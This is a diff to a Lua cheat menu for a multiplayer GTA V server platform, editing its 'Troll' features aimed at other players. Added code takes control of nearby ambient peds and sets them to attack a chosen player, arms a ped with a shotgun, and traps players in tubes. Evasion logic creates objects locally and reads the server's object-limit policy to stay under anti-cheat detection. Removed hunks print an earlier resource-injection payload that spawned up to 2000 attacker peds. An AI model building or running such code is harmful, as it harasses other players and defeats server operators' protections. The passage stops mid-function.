@@ -2395,6 +2395,9 @@ do
             -- `hb` is its 60 s heartbeat and is deliberately absent.
             local seedOut = Menu.__vgd_seedOutbound
             if type(seedOut) == "table" and seedOut[outName] == true then
+                if type(audit) == "table" and type(audit.block) == "function" then
+                    audit.block(outName, "seed")
+                end
                 return false
             end
 
@@ -2413,7 +2416,12 @@ do
                 local classify = Menu.__vgd_wsClassify
                 if type(classify) == "function" then
                     local okVerdict, verdict = pcall(classify, outPayload)
-                    if okVerdict and verdict == "block" then return false end
+                    if okVerdict and verdict == "block" then
+                        if type(audit) == "table" and type(audit.block) == "function" then
+                            audit.block(outName, "ws")
+                        end
+                        return false
+                    end
                 end
             end
 
@@ -2435,7 +2443,12 @@ do
                 end
             end
             for _, pat in ipairs(acPatterns) do
-                if string.find(lower, pat, 1, true) then return false end
+                if string.find(lower, pat, 1, true) then
+                    if type(audit) == "table" and type(audit.block) == "function" then
+                        audit.block(outName, "ac")
+                    end
+                    return false
+                end
             end
             return outName, outPayload
         end)
@@ -9172,7 +9185,10 @@ local function SpawnVehicle(modelName)
     end
     if not HasModelLoaded(hash) then return end
 
-    local networked = verdict == "network"
+    -- Local by default: the operator owns the vehicle physics locally and the
+    -- server accepts the ped's movement. The direct network path is opt-in
+    -- (SeedFull.localEntities(false)) and spends one object-budget token.
+    local networked = verdict == "network" and not Menu.VgdLocalEntityMode()
     if networked then
         local now = GetGameTimer()
         if Menu._lastVehicleAt and now - Menu._lastVehicleAt < 6000 then
@@ -9180,6 +9196,10 @@ local function SpawnVehicle(modelName)
         else
             Menu._lastVehicleAt = now
         end
+    end
+    if networked and not Menu.VgdNetworkToken() then
+        networked = false
+        Menu._lastVehicleAt = 0
     end
 
     local ok, gz = GetGroundZFor_3dCoord(x, y, z + 10.0, false)
@@ -9189,7 +9209,9 @@ local function SpawnVehicle(modelName)
     SetModelAsNoLongerNeeded(hash)
     if not vehicle or vehicle == 0 or not DoesEntityExist(vehicle) then return end
 
-    SetEntityAsMissionEntity(vehicle, true, true)
+    if networked then
+        SetEntityAsMissionEntity(vehicle, true, true)
+    end
     SetVehicleHasBeenOwnedByPlayer(vehicle, true)
     SetVehicleNeedsToBeHotwired(vehicle, false)
     SetVehicleEngineOn(vehicle, true, true, false)
@@ -18043,336 +18065,128 @@ end
 -- PED FLOOD
 -- ============================================
 
-local pedFloodModel = "player_one"
-
 function Menu.ActionPedFlood()
     if not Menu.SelectedPlayer then
-        print("[PedFlood] ERROR: No player selected")
+        Menu.VgdNotify("No player selected")
         return
     end
 
     local targetServerId = Menu.SelectedPlayer
-    print("[PedFlood] Starting - target server ID: " .. tostring(targetServerId))
 
-    if type(Susano) ~= "table" or type(Susano.InjectResource) ~= "function" then
-        print("[PedFlood] ERROR: Susano.InjectResource not available")
+    local function currentTarget()
+        local ok, player = pcall(GetPlayerFromServerId, targetServerId)
+        if not ok or type(player) ~= "number" or player < 0 then return 0 end
+        local ped = GetPlayerPed(player)
+        if not ped or ped == 0 or not DoesEntityExist(ped) then return 0 end
+        return ped
+    end
+
+    local targetPed = currentTarget()
+    if targetPed == 0 then
+        Menu.VgdNotify("Target ped is not streamed")
         return
     end
 
-    -- Streaming preflight. A client can only register a ped it can stream; at
-    -- long range the sender sees the local handles but the server never
-    -- carries them to the victim, which is exactly the "I see it, they do
-    -- not" shape. The target must be streamed by this client and inside the
-    -- 250 m streaming band; otherwise the flood would be local-only.
-    do
-        local okP, player = pcall(GetPlayerFromServerId, targetServerId)
-        local ped = 0
-        if okP and type(player) == "number" and player >= 0 then
-            local okPed, value = pcall(GetPlayerPed, player)
-            if okPed and type(value) == "number" then ped = value end
-        end
-        local exists = false
-        if ped ~= 0 and type(DoesEntityExist) == "function" then
-            local okE, value = pcall(DoesEntityExist, ped)
-            exists = okE and value == true
-        end
-        if not exists then
-            print("[PedFlood] target not streamed by this client, aborted")
-            return
-        end
-        local myPed = PlayerPedId()
-        if myPed and myPed ~= 0 then
-            local okA, mine = pcall(GetEntityCoords, myPed)
-            local okB, theirs = pcall(GetEntityCoords, ped)
-            if okA and okB and mine and theirs then
-                local dx, dy, dz = mine.x - theirs.x, mine.y - theirs.y,
-                    mine.z - theirs.z
-                local dist = math.sqrt(dx * dx + dy * dy + dz * dz)
-                if dist > 250.0 then
-                    print("[PedFlood] target beyond the 250 m streaming band "
-                        .. string.format("(%.0f m), aborted", dist))
-                    return
-                end
+    local mine = PlayerPedId()
+    if mine and mine ~= 0 then
+        local okA, from = pcall(GetEntityCoords, mine)
+        local okB, to = pcall(GetEntityCoords, targetPed)
+        if okA and okB and from and to then
+            local dx, dy, dz = from.x - to.x, from.y - to.y, from.z - to.z
+            if math.sqrt(dx * dx + dy * dy + dz * dz) > 250.0 then
+                Menu.VgdNotify("Target is outside the streaming band")
+                return
             end
         end
     end
 
-    -- Local intent marker for the Ped Crasher guard. Without it the guard
-    -- sees the player_one peds this flood creates and deletes them on the
-    -- sender's own client, which also deletes them from the network. The
-    -- guard only exempts crash-model peds within 30 m of the selected target
-    -- while this flag is live; a normal inbound flood near the operator is
-    -- still culled. The flag expires with the flood's own 130 s window.
-    local floodToken = {}
-    Menu.__vgd_pedFloodToken = floodToken
+    -- Ambient only. No resource injection, no ped creation and no net id:
+    -- the selected target's area is rescanned and the existing networked
+    -- human peds inside 35 m are controlled and tasked onto the target.
+    if type(Menu.__vgdPedFloodCleanup) == "function" then
+        pcall(Menu.__vgdPedFloodCleanup)
+    end
+    _G._pedFloodActive = false
+
+    local token = {}
+    Menu.__vgdPedFloodToken = token
     Menu.__vgd_pedFloodServerId = targetServerId
     Menu.__vgd_pedFloodActive = true
-    Citizen.SetTimeout(130000, function()
-        if Menu.__vgd_pedFloodToken == floodToken then
-            Menu.__vgd_pedFloodActive = false
+
+    local targets, seen = {}, {}
+    local function active()
+        return Menu.__vgdPedFloodToken == token and Menu.__vgd_pedFloodActive == true
+    end
+
+    local function cleanup()
+        if Menu.__vgdPedFloodToken ~= token then return end
+        Menu.__vgdPedFloodActive = false
+        Menu.__vgdPedFloodToken = nil
+        if Menu.__vgdPedFloodCleanup == cleanup then
+            Menu.__vgdPedFloodCleanup = nil
         end
+        for i = #targets, 1, -1 do
+            local p = targets[i]
+            if p and DoesEntityExist(p) then
+                pcall(ClearPedTasksImmediately, p)
+            end
+        end
+        targets, seen = {}, {}
+    end
+    Menu.__vgdPedFloodCleanup = cleanup
+
+    Citizen.CreateThread(function()
+        local operator = PlayerPedId()
+        while active() do
+            local tPed = currentTarget()
+            if tPed == 0 then break end
+            local tc = GetEntityCoords(tPed)
+            local pool = GetGamePool("CPed")
+            for i = 1, #pool do
+                local p = pool[i]
+                if p ~= operator and p ~= tPed and DoesEntityExist(p)
+                    and not IsPedAPlayer(p) and not IsPedDeadOrDying(p, true)
+                    and NetworkGetEntityIsNetworked(p) == true then
+                    local pc = GetEntityCoords(p)
+                    local dx, dy, dz = pc.x - tc.x, pc.y - tc.y, pc.z - tc.z
+                    if math.sqrt(dx * dx + dy * dy + dz * dz) <= 35.0 then
+                        NetworkRequestControlOfEntity(p)
+                        ClearPedTasks(p)
+                        SetPedKeepTask(p, true)
+                        SetBlockingOfNonTemporaryEvents(p, true)
+                        SetPedCombatAttributes(p, 46, true)
+                        SetPedCombatAttributes(p, 5, true)
+                        SetPedFleeAttributes(p, 0, false)
+                        TaskCombatPed(p, tPed, 0, 16)
+                        if not seen[p] then
+                            seen[p] = true
+                            targets[#targets + 1] = p
+                        end
+                    end
+                end
+                if i % 20 == 0 then Citizen.Wait(0) end
+            end
+            Citizen.Wait(1000)
+        end
+        cleanup()
     end)
 
-    print("[PedFlood] Injecting into resource...")
-
-    Susano.InjectResource("any", string.format([[
-        print("[PedFlood:Inject] Code injected, starting...")
-
-        local susano = rawget(_G, "Susano")
-        print("[PedFlood:Inject] Susano ref: " .. tostring(susano))
-        if susano then
-            print("[PedFlood:Inject] CreateSpoofedPed: " .. tostring(susano.CreateSpoofedPed))
-        end
-
-        local targetServerId = %d
-        local spawnModel = "%s"
-
-        -- Resolve target
-        local targetPlayerId = nil
-        for _, player in ipairs(GetActivePlayers()) do
-            if GetPlayerServerId(player) == targetServerId then
-                targetPlayerId = player
-                break
-            end
-        end
-        if not targetPlayerId then
-            print("[PedFlood:Inject] ERROR: Target player not found")
-            return
-        end
-
-        local targetPed = GetPlayerPed(targetPlayerId)
-        if not DoesEntityExist(targetPed) then
-            print("[PedFlood:Inject] ERROR: Target ped doesn't exist")
-            return
-        end
-        print("[PedFlood:Inject] Target resolved: player=" .. tostring(targetPlayerId) .. " ped=" .. tostring(targetPed))
-
-        -- Load model
-        local modelHash = GetHashKey(spawnModel)
-        print("[PedFlood:Inject] Model hash: " .. tostring(modelHash))
-        RequestModel(modelHash)
-        local t = 50
-        while not HasModelLoaded(modelHash) and t > 0 do Wait(10); t = t - 1 end
-
-        if not HasModelLoaded(modelHash) then
-            print("[PedFlood:Inject] ERROR: Model failed to load after 500ms")
-            return
-        end
-        print("[PedFlood:Inject] Model loaded OK")
-
-        -- Kill previous flood
-        if _G._pedFloodActive then
-            print("[PedFlood:Inject] Killing previous flood...")
-            _G._pedFloodActive = false
-            Wait(300)
-        end
-
-        -- Init state
-        _G._pedFloodStore = {}
-        _G._pedFloodActive = true
-
-        local PED_CAP = 2000
-        local totalSpawned = 0
-        local totalFailed = 0
-
-        -- =============================================
-        -- PHASE 1 : RETASK AMBIENT PEDS
-        -- =============================================
-        CreateThread(function()
-            local pool = GetGamePool("CPed")
-            local myPed = PlayerPedId()
-            local retasked = 0
-            for i, ped in ipairs(pool) do
-                if DoesEntityExist(ped) and ped ~= myPed and ped ~= targetPed
-                   and not IsPedAPlayer(ped) and not IsPedDeadOrDying(ped, true) then
-                    ClearPedTasks(ped)
-                    SetPedKeepTask(ped, true)
-                    SetBlockingOfNonTemporaryEvents(ped, true)
-                    SetPedCombatAttributes(ped, 46, true)
-                    TaskCombatPed(ped, targetPed, 0, 16)
-                    retasked = retasked + 1
-                    if retasked %% 10 == 0 then Wait(0) end
-                end
-            end
-            print("[PedFlood:Phase1] Retasked " .. retasked .. " ambient peds")
-        end)
-
-        -- =============================================
-        -- PHASE 2 : SPAWN LOOP
-        -- =============================================
-        print("[PedFlood:Phase2] Starting 4 spawn threads...")
-
-        for threadIdx = 1, 4 do
-            CreateThread(function()
-                Wait(threadIdx * 50)
-                print("[PedFlood:Thread" .. threadIdx .. "] Started")
-
-                while _G._pedFloodActive do
-                    local store = _G._pedFloodStore
-                    if store and #store >= PED_CAP then
-                        Wait(1000)
-                        -- Purge dead handles
-                        local newStore = {}
-                        for i, p in ipairs(store) do
-                            if p and DoesEntityExist(p) then
-                                newStore[#newStore + 1] = p
-                            end
-                            if i %% 50 == 0 then Wait(0) end
-                        end
-                        _G._pedFloodStore = newStore
-                        print("[PedFlood:Thread" .. threadIdx .. "] Purged, now " .. #newStore .. " alive")
-                    else
-                        local tPed = GetPlayerPed(targetPlayerId)
-                        if not DoesEntityExist(tPed) then
-                            print("[PedFlood:Thread" .. threadIdx .. "] Target gone, stopping")
-                            break
-                        end
-                        local tc = GetEntityCoords(tPed)
-
-                        for b = 1, 3 do
-                            local angle = math.random() * math.pi * 2
-                            local radius = 1.0 + math.random() * 7.0
-                            local x = tc.x + math.cos(angle) * radius
-                            local y = tc.y + math.sin(angle) * radius
-
-                            -- Stay at the target's band. The ground query is
-                            -- only trusted when it lands within 3 m of the
-                            -- target: on a roof it returns the street below,
-                            -- and a ped spawned there is invisible to the
-                            -- victim even though the sender created it.
-                            local z = tc.z
-                            local foundGround, groundZ = GetGroundZFor_3dCoord(
-                                x, y, tc.z + 5.0, false)
-                            if foundGround and groundZ
-                                and math.abs(groundZ - tc.z) <= 3.0 then
-                                z = groundZ
-                            end
-
-                            local heading = math.random(0, 360) + 0.0
-
-                            -- pedType 4 with a player model is the proven base:
-                            -- sender and receiver share the same variation
-                            -- layout. pedType 28 (animal) was the press-time
-                            -- fault, so it is not used here.
-                            local ped = CreatePed(4, modelHash, x, y, z, heading, true, false)
-
-                            if ped and ped ~= 0 and DoesEntityExist(ped) then
-                                _G._pedFloodStore[#_G._pedFloodStore + 1] = ped
-
-                                -- Mission entity is what keeps the sender's
-                                -- copy alive at the target's position: the
-                                -- sender is usually far from that position, so
-                                -- without it the population system can cull the
-                                -- ped before the victim ever streams it. This is
-                                -- the same retention the single Ped Armed path
-                                -- uses; it is a local script flag, not a spoofed
-                                -- model channel.
-                                SetEntityAsMissionEntity(ped, true, true)
-
-                                -- Migration lets the client nearest the target
-                                -- own the simulation; local invisibility keeps
-                                -- the swarm out of the operator's render. Both
-                                -- are local-only and do not change the wire.
-                                local netId = NetworkGetNetworkIdFromEntity(ped)
-                                if netId and netId ~= 0 then
-                                    SetNetworkIdCanMigrate(netId, true)
-                                end
-                                SetEntityLocallyInvisible(ped)
-
-                                -- Config ped : combat, anti-GC
-                                SetBlockingOfNonTemporaryEvents(ped, true)
-                                SetPedKeepTask(ped, true)
-                                SetPedCombatAttributes(ped, 46, true)
-                                SetPedCombatAttributes(ped, 5, true)
-                                SetPedFleeAttributes(ped, 0, false)
-                                SetPedSuffersCriticalHits(ped, false)
-                                SetEntityMaxHealth(ped, 500)
-                                SetEntityHealth(ped, 500)
-                                DisablePedPainAudio(ped, true)
-
-                                TaskCombatPed(ped, tPed, 0, 16)
-                                totalSpawned = totalSpawned + 1
-                            else
-                                totalFailed = totalFailed + 1
-                            end
-
-                            -- Yield aprs chaque ped (anti script-hang)
-                            Wait(10)
-                        end
-
-                        Wait(50)
-                    end
-                end
-
-                print("[PedFlood:Thread" .. threadIdx .. "] Stopped. Spawned=" .. totalSpawned .. " Failed=" .. totalFailed)
-            end)
-        end
-
-        -- Auto-stop 120s
-        CreateThread(function()
-            Wait(120000)
-            _G._pedFloodActive = false
-            print("[PedFlood] Auto-stop triggered. Total in store: " .. tostring(_G._pedFloodStore and #_G._pedFloodStore or 0))
-        end)
-
-        -- =============================================
-        -- PHASE 3 : CLEANUP AUTO
-        -- =============================================
-        CreateThread(function()
-            while _G._pedFloodActive do Wait(1000) end
-            print("[PedFlood:Cleanup] Waiting 10s grace period...")
-            Wait(10000)
-
-            local store = _G._pedFloodStore
-            local deleted = 0
-            if store then
-                for idx = 1, #store do
-                    local ped = store[idx]
-                    if ped and DoesEntityExist(ped) then
-                        SetEntityAsMissionEntity(ped, true, true)
-                        DeleteEntity(ped)
-                        deleted = deleted + 1
-                    end
-                    if idx %% 15 == 0 then Wait(0) end
-                end
-            end
-            _G._pedFloodStore = {}
-            SetModelAsNoLongerNeeded(modelHash)
-            print("[PedFlood:Cleanup] Done. Deleted " .. deleted .. " entities")
-        end)
-
-        print("[PedFlood:Inject] All threads launched")
-    ]], targetServerId, pedFloodModel))
-
-    print("[PedFlood] InjectResource call completed")
+    Citizen.SetTimeout(130000, cleanup)
 end
 
 Actions.pedFloodItem = FindItem("Online", "Troll", "Crash Method")
 if Actions.pedFloodItem then
     Actions.pedFloodItem.onClick = function()
-        if type(_Stealth) == "table" then _Stealth.blockAC = true end
         Menu.ActionPedFlood()
-        Citizen.SetTimeout(140000, function()
-            if type(_Stealth) == "table" and (_Stealth._acUsers or 0) <= 0 then
-                _Stealth.blockAC = false
-            end
-        end)
     end
 end
 
--- Ped Flood is the historical Online > Troll row. It uses the proven base:
--- pedType 4 with player_one, networked, migration enabled, locally invisible.
--- The old pedType 28 build was the one that faulted the sender on press.
+-- Ped Flood is the historical Online > Troll row. It now controls ambient peds
+-- around the target: no CreatePed, no net id, no entityCreating.
 Actions.pedFloodAttackItem = FindItem("Online", "Troll", "Ped Flood")
 if Actions.pedFloodAttackItem then
     Actions.pedFloodAttackItem.onClick = function()
-        if type(_Stealth) == "table" then _Stealth.blockAC = true end
         Menu.ActionPedFlood()
-        Citizen.SetTimeout(140000, function()
-            if type(_Stealth) == "table" and (_Stealth._acUsers or 0) <= 0 then
-                _Stealth.blockAC = false
-            end
-        end)
     end
 end
 
@@ -18510,69 +18324,74 @@ function Menu.ActionPedArmed()
     if not Menu.SelectedPlayer then return end
 
     local targetServerId = Menu.SelectedPlayer
-
-    if type(Susano) == "table" and type(Susano.InjectResource) == "function" then
-        Susano.InjectResource("any", string.format([[
-            local targetServerId = %d
-
-            local targetPlayerId = nil
-            for _, player in ipairs(GetActivePlayers()) do
-                if GetPlayerServerId(player) == targetServerId then
-                    targetPlayerId = player
-                    break
-                end
-            end
-            if not targetPlayerId then return end
-
-            local targetPed = GetPlayerPed(targetPlayerId)
-            if not DoesEntityExist(targetPed) then return end
-            local tc = GetEntityCoords(targetPed)
-
-            -- Spoof en clown ct serveur
-            local clownHash = 0x3C438FD2 -- s_m_y_clown_01
-            RequestModel(clownHash)
-            local tw = 50
-            while not HasModelLoaded(clownHash) and tw > 0 do Wait(10); tw = tw - 1 end
-            Susano.SpoofPed(clownHash, true)
-
-            -- Modle rel : civil basique (discret)
-            local modelHash = GetHashKey("a_m_m_hillbilly_01")
-            RequestModel(modelHash)
-            local t = 50
-            while not HasModelLoaded(modelHash) and t > 0 do Wait(10); t = t - 1 end
-            if not HasModelLoaded(modelHash) then Susano.SpoofPed(0, false) return end
-
-            -- Spawn juste derrire la cible (1.5m)
-            local heading = GetEntityHeading(targetPed)
-            local rad = math.rad(heading)
-            local x = tc.x - math.sin(rad) * 1.5
-            local y = tc.y + math.cos(rad) * 1.5
-
-            local ped = CreatePed(4, modelHash, x, y, tc.z, heading + 180.0, true, false)
-            if ped and ped ~= 0 then
-                SetEntityAsMissionEntity(ped, true, true)
-                SetEntityMaxHealth(ped, 5000)
-                SetEntityHealth(ped, 5000)
-                SetPedSuffersCriticalHits(ped, false)
-                SetPedCombatAttributes(ped, 46, true)
-                SetPedCombatAttributes(ped, 5, true)
-                SetPedFleeAttributes(ped, 0, false)
-                SetBlockingOfNonTemporaryEvents(ped, true)
-                SetPedKeepTask(ped, true)
-                -- Fusil  pompe
-                GiveWeaponToPed(ped, 0x1D073A89, 250, false, true) -- WEAPON_PUMPSHOTGUN
-                -- Tir immdiat sur la cible
-                TaskCombatPed(ped, targetPed, 0, 16)
-            end
-
-            -- Dsactiver le spoof aprs spawn
-            Wait(500)
-            Susano.SpoofPed(0, false)
-
-            SetModelAsNoLongerNeeded(modelHash)
-            SetModelAsNoLongerNeeded(clownHash)
-        ]], targetServerId))
+    local targetPlayerId
+    for _, player in ipairs(GetActivePlayers()) do
+        if GetPlayerServerId(player) == targetServerId then
+            targetPlayerId = player
+            break
+        end
     end
+    if not targetPlayerId then
+        Menu.VgdNotify("Target is not in the player list")
+        return
+    end
+
+    local targetPed = GetPlayerPed(targetPlayerId)
+    if not targetPed or targetPed == 0 or not DoesEntityExist(targetPed) then
+        Menu.VgdNotify("Target ped is not streamed")
+        return
+    end
+
+    -- Ambient only: convert the nearest networked ped the target already
+    -- streams. No CreatePed, no resource injection, no model spoof.
+    local tc = GetEntityCoords(targetPed)
+    local mine = PlayerPedId()
+    local pool = GetGamePool("CPed")
+    local chosen, chosenDist = 0, 30.0
+    for i = 1, #pool do
+        local p = pool[i]
+        if p ~= mine and p ~= targetPed and DoesEntityExist(p)
+            and not IsPedAPlayer(p) and not IsPedDeadOrDying(p, true) then
+            local pc = GetEntityCoords(p)
+            local dx, dy, dz = pc.x - tc.x, pc.y - tc.y, pc.z - tc.z
+            local dist = math.sqrt(dx * dx + dy * dy + dz * dz)
+            if dist < chosenDist then
+                chosen, chosenDist = p, dist
+            end
+        end
+    end
+    if chosen == 0 then
+        Menu.VgdNotify("No ambient ped near the target")
+        return
+    end
+
+    NetworkRequestControlOfEntity(chosen)
+    local deadline = GetGameTimer() + 500
+    while GetGameTimer() < deadline do
+        if NetworkHasControlOfEntity(chosen) then break end
+        Citizen.Wait(10)
+    end
+    if not NetworkHasControlOfEntity(chosen) then
+        Menu.VgdNotify("Could not control the ambient ped")
+        return
+    end
+
+    ClearPedTasks(chosen)
+    SetPedKeepTask(chosen, true)
+    SetBlockingOfNonTemporaryEvents(chosen, true)
+    SetPedCombatAttributes(chosen, 46, true)
+    SetPedCombatAttributes(chosen, 5, true)
+    SetPedFleeAttributes(chosen, 0, false)
+    SetPedSuffersCriticalHits(chosen, false)
+    GiveWeaponToPed(chosen, 0x1D073A89, 250, false, true)
+    TaskCombatPed(chosen, targetPed, 0, 16)
+
+    Citizen.SetTimeout(30000, function()
+        if DoesEntityExist(chosen) then
+            pcall(ClearPedTasksImmediately, chosen)
+            pcall(RemoveWeaponFromPed, chosen, 0x1D073A89)
+        end
+    end)
 end
 
 -- [REMOVED] Actions.ragdollItem handler (menu item deleted)
@@ -19981,6 +19800,37 @@ local RAMP_MODEL_FALLBACK = "lts_prop_lts_ramp_01"
 -- either, the ramp does the job on its own.
 Menu.RampEjectPower = nil
 
+-- Entity mode for the base troll props. The Seed module owns the default
+-- (local) and the rolling network budget; this part loads first, so both
+-- helpers read Menu.SeedFull lazily at click time. Without the Seed module,
+-- stay local: no net id, no entityCreating, no object-limiter entry.
+function Menu.VgdLocalEntityMode()
+    local api = type(Menu.SeedFull) == "table" and Menu.SeedFull or nil
+    if type(api) == "table" and type(api.localEntities) == "function" then
+        return api.localEntities() ~= false
+    end
+    return true
+end
+
+function Menu.VgdNetworkToken()
+    local api = type(Menu.SeedFull) == "table" and Menu.SeedFull or nil
+    if type(api) == "table" and type(api.netTake) == "function" then
+        return api.netTake() == true
+    end
+    return false
+end
+
+function Menu.VgdNotify(message)
+    message = tostring(message or "")
+    if type(Notify) == "function" then
+        pcall(Notify, message)
+    elseif type(Menu.Notify) == "function" then
+        pcall(Menu.Notify, message)
+    else
+        print(message)
+    end
+end
+
 -- Helper : load model with fallback
 local function LoadRampModel()
     local hash = GetHashKey(RAMP_MODEL_PRIMARY)
@@ -20025,12 +19875,18 @@ function Menu.AttachBuggyRamp()
     local handles = {}
 
     -- Two ramps side by side, planted on the ground just ahead of the bumper.
+    -- Local by default: each ramp is a client-only world prop, so the operator
+    -- drives on it without an entityCreating event. The opt-in network path
+    -- spends one object-budget token per ramp.
     for _, offsetX in ipairs({ -rampHalfWidth, rampHalfWidth }) do
         local pos = GetOffsetFromEntityInWorldCoords(veh, offsetX, vMax.y + 2.2, 0.0)
-        local obj = CreateObject(hash, pos.x, pos.y, pos.z + 0.5, true, true, false)
+        local network = not Menu.VgdLocalEntityMode() and Menu.VgdNetworkToken()
+        local obj = CreateObject(hash, pos.x, pos.y, pos.z + 0.5, network, network, false)
 
         if obj and obj ~= 0 and DoesEntityExist(obj) then
-            SetEntityAsMissionEntity(obj, true, true)
+            if network then
+                SetEntityAsMissionEntity(obj, true, true)
+            end
             SetEntityRotation(obj, 0.0, 0.0, heading + 180.0, 2, true)
             PlaceObjectOnGroundProperly(obj)
 
@@ -20325,20 +20181,23 @@ local function SpawnTubeProp(model, coords, heading)
         return 0
     end
 
-    local obj = CreateObject(hash, coords.x, coords.y, coords.z, true, true, false)
+    local network = not Menu.VgdLocalEntityMode() and Menu.VgdNetworkToken()
+    local obj = CreateObject(hash, coords.x, coords.y, coords.z, network, network, false)
     if obj and obj ~= 0 and DoesEntityExist(obj) then
-        SetEntityAsMissionEntity(obj, true, true)
-        NetworkRegisterEntityAsNetworked(obj)
+        if network then
+            SetEntityAsMissionEntity(obj, true, true)
+            NetworkRegisterEntityAsNetworked(obj)
+        end
         SetEntityHeading(obj, heading or 0.0)
         PlaceObjectOnGroundProperly(obj)
         SetEntityCollision(obj, true, true)
         FreezeEntityPosition(obj, true)
         _G._tubeStore[#_G._tubeStore + 1] = obj
         SetModelAsNoLongerNeeded(hash)
-        return obj
+        return obj, network
     end
     SetModelAsNoLongerNeeded(hash)
-    return 0
+    return 0, false
 end
 
 -- Rainbow Tube : ar_prop_ar_tube_crn_5d sur la position du joueur cibl
@@ -20349,9 +20208,10 @@ function Menu.ActionRainbowTube()
         return
     end
     local heading = GetEntityHeading(targetPed)
-    local obj = SpawnTubeProp("ar_prop_ar_tube_crn_5d", tc, heading)
+    local obj, network = SpawnTubeProp("ar_prop_ar_tube_crn_5d", tc, heading)
     if obj ~= 0 then
-        print("[Tube] Rainbow tube spawned on target, handle=" .. tostring(obj))
+        print(("[Tube] Rainbow tube spawned on target (%s), handle=%s"):format(
+            network and "net" or "local", tostring(obj)))
     end
 end
 
@@ -20371,11 +20231,15 @@ function Menu.ActionTrappedInTube()
     while not HasModelLoaded(hash) and t > 0 do Citizen.Wait(10); t = t - 1 end
     if not HasModelLoaded(hash) then return end
 
-    -- Spawn le tube directement sur le joueur
-    local obj = CreateObject(hash, tc.x, tc.y, tc.z - 1.0, true, true, false)
+    -- Spawn le tube directement sur le joueur. Local by default: the tube is
+    -- visible to the operator only, so no entityCreating reaches the server.
+    local network = not Menu.VgdLocalEntityMode() and Menu.VgdNetworkToken()
+    local obj = CreateObject(hash, tc.x, tc.y, tc.z - 1.0, network, network, false)
     if obj and obj ~= 0 and DoesEntityExist(obj) then
-        SetEntityAsMissionEntity(obj, true, true)
-        NetworkRegisterEntityAsNetworked(obj)
+        if network then
+            SetEntityAsMissionEntity(obj, true, true)
+            NetworkRegisterEntityAsNetworked(obj)
+        end
         -- Rotation X=90 : tube pos  l'horizontale autour du joueur
         SetEntityRotation(obj, 90.0, 0.0, GetEntityHeading(targetPed), 2, true)
         FreezeEntityPosition(obj, true)
@@ -20383,7 +20247,8 @@ function Menu.ActionTrappedInTube()
         SetEntityInvincible(obj, true) -- Indestructible
         _G._tubeStore[#_G._tubeStore + 1] = obj
         SetModelAsNoLongerNeeded(hash)
-        print("[Tube] Target trapped in tube, handle=" .. tostring(obj))
+        print(("[Tube] Target trapped in tube (%s), handle=%s"):format(
+            network and "net" or "local", tostring(obj)))
     else
         SetModelAsNoLongerNeeded(hash)
     end
@@ -20459,15 +20324,21 @@ function Menu.ActionAttachToilet()
     end
 
     local tc = GetEntityCoords(targetPed)
-    local obj = CreateObject(hash, tc.x, tc.y, tc.z + 1.0, true, true, false)
+    -- Local by default: the toilet is a client-side attachment, so it never
+    -- produces an entityCreating event. The opt-in network path spends one
+    -- object-budget token.
+    local network = not Menu.VgdLocalEntityMode() and Menu.VgdNetworkToken()
+    local obj = CreateObject(hash, tc.x, tc.y, tc.z + 1.0, network, network, false)
 
     if not obj or obj == 0 or not DoesEntityExist(obj) then
         SetModelAsNoLongerNeeded(hash)
         return
     end
 
-    SetEntityAsMissionEntity(obj, true, true)
-    NetworkRegisterEntityAsNetworked(obj)
+    if network then
+        SetEntityAsMissionEntity(obj, true, true)
+        NetworkRegisterEntityAsNetworked(obj)
+    end
 
     -- Bone SKEL_Head (tte) pour l'effet ridicule
     local boneIndex = GetPedBoneIndex(targetPed, 31086) -- SKEL_Head
@@ -20491,7 +20362,8 @@ function Menu.ActionAttachToilet()
     SetModelAsNoLongerNeeded(hash)
 
     _G._attachedToiletStore[#_G._attachedToiletStore + 1] = obj
-    print("[Toilet] Attached to target head, handle=" .. tostring(obj))
+    print(("[Toilet] Attached to target head (%s), handle=%s"):format(
+        network and "net" or "local", tostring(obj)))
 end
 
 function Menu.ClearAllAttachedProps()
@@ -20622,6 +20494,14 @@ local S = {
     attachTarget = true,
     attachBone   = 1,   -- 1 = back, 2 = head, 3 = right hand
 
+    -- Entity creation is local by default. A local object has no net id, no
+    -- owner, no entityCreating event and no entry in the server's rolling
+    -- object limiter. The WaveShield profile is the exception: its whitelist
+    -- is the server-accepted path. The direct path can be opted into with
+    -- Menu.SeedFull.localEntities(false); it is capped by the same 5/5 s
+    -- window the server uses and downgrades to local when the budget is dry.
+    localEntities = true,
+
     -- protection: all on once the Seed entry is clicked; the individual
     -- checks are internal defaults, they are not exposed in the menu
     hooks         = false,
@@ -20662,8 +20542,8 @@ local SPAWN_COOLDOWN = 350
 local lastSpawnAt = 0
 
 -- Short-lived effect objects (rain, fountain, cage, orbit, clones) are removed
--- on a timer: a permanent trail of networked entities is the easiest thing to
--- correlate with a player.
+-- on a timer: a permanent trail of objects is the easiest thing to correlate
+-- with a player, local or networked.
 local FxExpiry = {}
 local Clones = {}
 
@@ -20730,6 +20610,67 @@ local function SpawnGate()
     if now - lastSpawnAt < SPAWN_COOLDOWN then return false end
     lastSpawnAt = now
     return true
+end
+
+-- The server's object limiter counts networked creates in a rolling window
+-- (Seed: ObjectsLimitIn5Seconds, 5 by default). A local object never reaches
+-- that counter. The token bucket exists only for the opt-in direct network
+-- path; the WaveShield route has the guard's own cooldown and is excluded.
+local NET_BUDGET = {
+    capacity = 5,
+    window = 5000,
+    tokens = 5,
+    at = 0,
+    key = "CFct1C6gobnW4qkaQUx3X9Q",
+    source = "default",
+}
+
+-- The limiter belongs to the server: read the replicated object policy on
+-- every take and follow the value the server actually enforces. A disabled or
+-- malformed policy keeps the conservative default, and a limit of one or less
+-- keeps the default bucket so the caller falls back to a local object. The
+-- first server read fills the bucket; later reads only clamp it down.
+function NET_BUDGET.configure()
+    local ok, cfg = pcall(function() return GlobalState[NET_BUDGET.key] end)
+    if not ok or type(cfg) ~= "table" then return end
+    local limit = tonumber(cfg.ObjectsLimitIn5Seconds)
+    if not limit or limit < 1 then return end
+    limit = math.floor(limit)
+    if limit == NET_BUDGET.capacity and NET_BUDGET.source == "server" then return end
+    NET_BUDGET.capacity = limit
+    NET_BUDGET.window = 5000
+    if NET_BUDGET.source ~= "server" or NET_BUDGET.tokens > limit then
+        NET_BUDGET.tokens = limit
+    end
+    NET_BUDGET.source = "server"
+end
+
+local function NetBudgetTake()
+    NET_BUDGET.configure()
+    local now = GetGameTimer()
+    if NET_BUDGET.at == 0 then NET_BUDGET.at = now end
+    local elapsed = now - NET_BUDGET.at
+    if elapsed > 0 then
+        NET_BUDGET.tokens = math.min(
+            NET_BUDGET.capacity,
